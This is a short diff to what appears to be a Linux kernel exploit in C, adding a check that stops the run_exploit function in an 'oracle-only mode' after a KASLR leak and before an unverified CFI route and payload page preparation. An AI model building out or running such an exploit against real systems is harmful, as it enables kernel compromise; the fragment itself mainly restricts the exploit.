@@ -227,6 +227,10 @@ int run_exploit(int argc, char **argv) {
     pr_error("slide kaslr leak failed\n");
     return 1;
   }
+  if (!target_unverified_route_enabled()) {
+    pr_warning("CHYC1 oracle-only mode: stopping before the unverified waiter/CFI route\n");
+    return 0;
+  }
 
   pin_to_core(CORE);
   page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
